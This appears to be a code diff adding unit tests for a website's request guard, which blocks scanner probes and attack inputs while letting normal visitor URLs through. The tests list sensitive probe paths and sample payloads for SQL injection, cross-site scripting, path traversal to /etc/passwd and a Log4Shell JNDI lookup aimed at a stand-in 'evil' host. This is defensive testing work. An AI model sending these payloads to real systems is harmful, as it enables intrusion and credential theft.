@@ -108,3 +108,28 @@ describe('short links', () => {
     vi.unstubAllGlobals()
   })
 })
+
+import { suspicious, maskIp } from '../functions/_guard'
+import { readFileSync } from 'node:fs'
+describe('automatic blocking', () => {
+  it('flags hacking tools', () => {
+    for (const p of ['/wp-login.php', '/wp-admin/', '/.env', '/.git/config', '/phpmyadmin/', '/xmlrpc.php', '/index.php', '/cgi-bin/luci', '/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php', '/backup.sql', '/config.json', '/.aws/credentials', '/server-status'])
+      expect(suspicious(p, ''), p).not.toBeNull()
+    expect(suspicious('/api/youtube', '?url=1%27%20UNION%20SELECT%20password%20FROM%20users')).not.toBeNull()
+    expect(suspicious('/ideas/x', '?q=%3Cscript%3Ealert(1)%3C/script%3E')).not.toBeNull()
+    expect(suspicious('/api/content', '?f=..%2F..%2Fetc%2Fpasswd')).not.toBeNull()
+    expect(suspicious('/api/content', '?x=%24%7Bjndi:ldap://evil/a%7D')).not.toBeNull()
+    expect(suspicious('/tools/countdown', "?id=1' or '1'='1")).not.toBeNull()
+  })
+  it('never flags real visitors', () => {
+    const paths = ['/', '/tools', '/tools/countdown', '/ideas/how-i-work', '/studio/some-film', '/projects/x', '/s/4Jy3Xuv', '/api/content', '/api/config', '/api/collect', '/api/admin/users', '/sitemap.xml', '/admin', '/admin/settings', '/account', '/assets/index-Cx4XtKWm.js', '/og.png', '/favicon.svg', '/robots.txt', '/.well-known/security.txt', '/amazon-rank-finder', '/links', '/card', '/privacy']
+    for (const p of paths) expect(suspicious(p, ''), p).toBeNull()
+    expect(suspicious('/api/youtube', '?url=https%3A%2F%2Fwww.youtube.com%2Fwatch%3Fv%3DdQw4w9WgXcQ%26t%3D42')).toBeNull()
+    expect(suspicious('/ideas/x', '?fbclid=IwAR0abc&utm_source=whatsapp&utm_campaign=spring sale or more')).toBeNull()
+    expect(suspicious('/api/react', '?slug=what-i-learned-in-2024&type=article')).toBeNull()
+  })
+  it('shows only part of an address', () => {
+    expect(maskIp('203.0.113.77')).toBe('203.0.113.x')
+    expect(maskIp('2001:db8:abcd:12::1')).toBe('2001:db8:abcd:…')
+  })
+})
